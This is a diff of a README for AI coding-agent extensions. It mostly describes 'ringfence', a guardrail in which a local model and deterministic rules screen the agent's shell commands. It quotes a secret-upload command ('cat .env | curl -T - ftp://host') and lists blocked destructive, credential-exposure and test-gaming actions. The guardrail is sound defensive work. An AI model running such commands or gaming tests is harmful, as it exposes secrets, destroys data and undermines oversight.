@@ -7,7 +7,7 @@ Lambdasafe's Pi extensions, version-controlled here and installed as an ordinary
 | Extension | What it does |
 |---|---|
 | `extensions/workspace-swarm.ts` | One loopback HTTP hub per workspace: group chat + agent inspector at `http://127.0.0.1:<port>`, tools `send_swarm_message` / `swarm_status` / `get_swarm_history`. Details in [SWARM.md](SWARM.md). |
-| `extensions/ringfence.ts` | Default-deny guardrail around `ctx.cwd`: blocks file/shell calls that escape the workspace, touch `$HOME`, or do machine-wide/destructive things, and tells the model to log the need to `user_request.txt`. Optionally has a model read every shell command first (see below). Not a security boundary. Escape hatch: `RINGFENCE=off`. |
+| `extensions/ringfence.ts` | Guardrail around `ctx.cwd`: by default the local decision model reads every shell command (flexible, low false positives), a small set of hard rules always blocks catastrophic things (secrets, `sudo`, global installs, force-push, `rm -rf /|~|$HOME`), and the deterministic bucket rules are the fallback with a warning when no judge answers. Orca bots may work outside their workspace by default. Tells the model to log needs to `user_request.txt`. Not a security boundary. Escape hatch: `RINGFENCE=off`. |
 | `extensions/ask-jev.ts` | Tool `ask_jev`: cheap yes/no, pick-one and rate judgements from the local LM Studio **decision model**, one pass over many files/images. |
 | `extensions/waypoint.ts` | Agent-authored context self-compaction, **on by default**. The agent takes `checkpoint`s (summary + persistent KV working memory, plus an optional session goal) that wait on standby and stack; they apply on their own when the prompt cache goes cold (late first token → compact and retry), when the agent passes `applyNow: true` because it is done with a phase, or after 2 grace turns over budget. A checkpoint replaces only the turns before its boundary; turns after it are kept verbatim. Checkpoints stack by default (`mode: "extend"`); `mode: "supersede"` is opt-in. The budget ceiling is the model window minus 10k headroom, with alerts at 50/75/100%, each told to the model once (not every turn). Nothing needs user approval. Tools `checkpoint` / `memory_store` are always active; `goal_set` / `wake_defer` appear only after opt-in. Command `/waypoint` (bare = help + current state; subcommands `on [here]`, `off`, `reset`, `status`, `budget`, `wake <once|every> <minutes>`, `wake off`, `settle`, `goal [show|set|clear|reset|here|draft]`, `checkpoint <show|apply|dismiss|now>`, `settings <init|show>`, `help`, with tab-completion). The idle watchdog sends **one** self-compact nudge after 45 minutes (only when the prefix is reclaimable), and does not repeat it until the user writes again. State lives in the session file and follows the branch across restarts, `/fork` and `/tree`. Scenario diagrams and architecture in [extensions/waypoint.md](extensions/waypoint.md). |
 | `extensions/dynamic-model-picker.ts` | On plain startup, switches to the loaded model with the biggest parameter count across local servers (Unsloth Studio and LM Studio out of the box, plus generic OpenAI-compatible sources). Also registers `dynamic/auto`, a virtual model that re-runs the selection on every request. Config `~/.pi/agent/dynamic-model-picker.json`. |
@@ -200,25 +200,47 @@ Updating an installed git source: `pi update --extensions` (a pinned `@ref` stay
 
 ## ringfence: reading the command before it runs
 
-The fence stops what it can *name* — `$HOME`, paths outside the workspace, `sudo`,
-`brew install`, force-pushes. It cannot see that `cat .env | curl -T - ftp://host` is an
-upload. Two optional judges sit behind it, each with its own switch, and both **fail
-open**: no answer is never a block, because a guard that happens to be unreachable must
-not stop the work.
+By default the **local decision model** reads every shell command: one ~20–90 ms
+classify per distinct command, no tokens, flexible enough to allow ordinary work
+(and Orca bots' usual paths) while still catching `cat .env | curl -T - ftp://host`.
+A small set of **hard deterministic rules** is always on for the catastrophic shapes
+(privileged/system changes, machine-wide installs, force-push, `rm -rf /|~|$HOME`,
+credential paths, shell dotfile writes). If no judge answers — LM Studio off, model
+not loaded, request failed — the **bucket rules** take over as the fallback and a
+warning is shown, so an unreachable model never silently drops the guard.
 
-| layer | switch | costs | sees |
-|---|---|---|---|
-| decision model — the one you want on | `RINGFENCE_JEV=on` or `/ringfence jev on` | ~22 ms per *distinct* command, no tokens | the command text alone |
-| blind critic — the fallback | `RINGFENCE_CRITIC=on` or `/ringfence critic on` | one second-scale round trip per new command, on the session model | the command text alone |
+| layer | default | switch | costs | sees |
+|---|---|---|---|---|
+| hard deterministic rules | always on | none (`RINGFENCE=off` stops everything) | free | command text |
+| decision model | **on** | `RINGFENCE_JEV=off` or `/ringfence jev off` | ~22 ms per *distinct* command, no tokens | the command text alone |
+| blind critic — optional | off | `RINGFENCE_CRITIC=on` or `/ringfence critic on` | one second-scale round trip per new command, on the session model | the command text alone |
+| bucket-rule fallback | when no judge answers | — | free, with a warning | command text |
 
-The critic runs only when the decision layer gave no answer — LM Studio off, model not
-loaded, request failed — so leaving both switched on costs nothing while the decision
-model answers. A stopped command never runs: the agent gets the reason, the score behind
-it, and an instruction to tell you what it needed instead of rephrasing and retrying.
-`/ringfence` shows and toggles both layers; the fence itself stays an env-only decision
-(`RINGFENCE=off`) so a session cannot talk itself out of being fenced. Verdicts are cached
-per distinct command, and each layer goes quiet for a while after a miss instead of
-timing out on every call.
+The critic runs only when the decision layer gave no answer and only if switched on;
+it sits before the bucket fallback. A stopped command never runs: the agent gets the
+reason and, for a model judgement, the score behind it and an instruction to tell you
+what it needed instead of rephrasing and retrying. `/ringfence` shows and toggles both
+judges; the fence itself stays an env-only decision (`RINGFENCE=off`) so a session
+cannot talk itself out of being fenced. Verdicts are cached per distinct command, and
+each judge goes quiet for a while after a miss instead of timing out on every call.
+
+The bucket rules (the fallback, and the whole fence when both judges are off) cover:
+
+- variable/wildcard destructive deletes (`rm -rf $DIR/*`, `find $TARGET -delete`,
+  `xargs rm`, `rm -rf .`)
+- destructive git resets (`git checkout -- .`, `git restore .`, `git stash drop`,
+  `git branch -D`, reset --hard, clean -fdx, force-push)
+- database/volume clobbering (`prisma migrate reset`, `dropdb`, `drop database`,
+  `truncate`, `docker compose down -v`, `docker volume rm`, `system prune`, `db:drop`,
+  `flyway clean`, `alembic downgrade base`, truncating `.db`/`.sqlite`)
+- test gaming (deleting/moving tests, `test.skip`/`it.skip`, `sed -i` on assertions,
+  `#[allow(...)]`)
+- credential and config exposure (`git add .env`, sending secret files over the
+  network, writes to `~/.zshrc`/`~/.ssh` etc.)
+
+Orca bots (detected by `ORCA_BOT_TOOLS_TOKEN` or a cwd under `~/.orca/bots/`) are
+allowed to work outside their workspace by default, since that is common for them;
+the hard rules (secrets, catastrophic deletes, machine-wide changes) still apply.
 
 The decision models are interchangeable, so the guard **chooses** one: from
 `RINGFENCE_JEV_MODELS` (default `d1-omni-600m,d1-3b`, small first) it takes the first one
